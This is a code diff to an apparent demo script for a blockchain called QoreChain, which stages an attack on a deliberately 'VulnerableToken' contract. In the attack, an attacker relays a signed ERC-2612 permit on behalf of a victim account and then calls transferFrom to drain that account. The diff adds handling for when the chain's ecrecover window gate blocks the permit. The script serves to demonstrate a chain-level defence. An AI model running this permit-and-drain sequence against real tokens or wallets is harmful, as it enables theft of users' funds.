@@ -4,7 +4,7 @@
  *  2. A signs an ERC-2612 permit as V offline and relays it from A's own account -> V drained.
  */
 import { type Address } from "viem";
-import { pub, wallet, victim, attacker, tokenAbi, loadDeployments, signPermit, recordTx, fmt, c, step, txLine } from "./lib.ts";
+import { pub, wallet, victim, attacker, tokenAbi, loadDeployments, signPermit, recordTx, revertReason, fmt, c, step, txLine } from "./lib.ts";
 
 const d = loadDeployments();
 const token = d.contracts.VulnerableToken as Address;
@@ -21,7 +21,7 @@ try {
   await pub.waitForTransactionReceipt({ hash: h });
   console.log(c.red(`  accepted?! ${h}: V has an open EVM window (or this node has no PQ enforcement). Close it for the demo.`));
 } catch (e) {
-  console.log(c.green("  REFUSED by QoreChain: ") + c.dim(((e as Error).message.match(/(pqc[^\n]*|codespace[^\n]*)/i)?.[0] ?? (e as Error).message.split("\n")[0]).slice(0, 160)));
+  console.log(c.green("  REFUSED by QoreChain: ") + c.dim(((e as Error).message.match(/(no open EVM[^\n]*|authoris[^\n]*|pqc[^\n]*)/i)?.[0] ?? (e as Error).message.split("\n").find((l) => /Details:/.test(l)) ?? (e as Error).message.split("\n")[0]).slice(0, 200)));
   console.log("  account-layer PQ enforcement works. V's account is safe... right?");
 }
 
@@ -31,7 +31,20 @@ const deadline = BigInt(Math.floor(Date.now() / 1000) + 3600);
 const p = await signPermit(token, A.address, bv, deadline);
 console.log(c.dim(`  permit(owner=V, spender=A, value=${fmt(bv)}, nonce=${p.nonce}) sig v=${p.v} r=${p.r.slice(0, 12)}…`));
 const wa = wallet(A);
-const h1 = await wa.writeContract({ address: token, abi: tokenAbi, functionName: "permit", args: [p.owner, A.address, bv, deadline, p.v, p.r, p.s] });
+const args = [p.owner, A.address, bv, deadline, p.v, p.r, p.s] as const;
+try {
+  await pub.simulateContract({ account: A, address: token, abi: tokenAbi, functionName: "permit", args });
+} catch (e) {
+  // QoreChain v3.2.8+: in-contract ecrecover only succeeds while the signer's own EVM window is live.
+  console.log(`  ${c.green("BLOCKED by QoreChain's ecrecover window gate")}: ${revertReason(e)}`);
+  const h = await wa.writeContract({ address: token, abi: tokenAbi, functionName: "permit", args, gas: 200_000n });
+  const rc = await pub.waitForTransactionReceipt({ hash: h });
+  txLine(`permit (status=${rc.status})`, h);
+  recordTx("attackVulnerableWindowClosed", h);
+  console.log(c.dim("  V has no live window, so ecrecover(V's sig) returns address(0). Now try it while V's window is open: demo/06-window-race.ts"));
+  process.exit(0);
+}
+const h1 = await wa.writeContract({ address: token, abi: tokenAbi, functionName: "permit", args });
 await pub.waitForTransactionReceipt({ hash: h1 });
 txLine("permit       ", h1);
 const h2 = await wa.writeContract({ address: token, abi: tokenAbi, functionName: "transferFrom", args: [V.address, A.address, bv] });
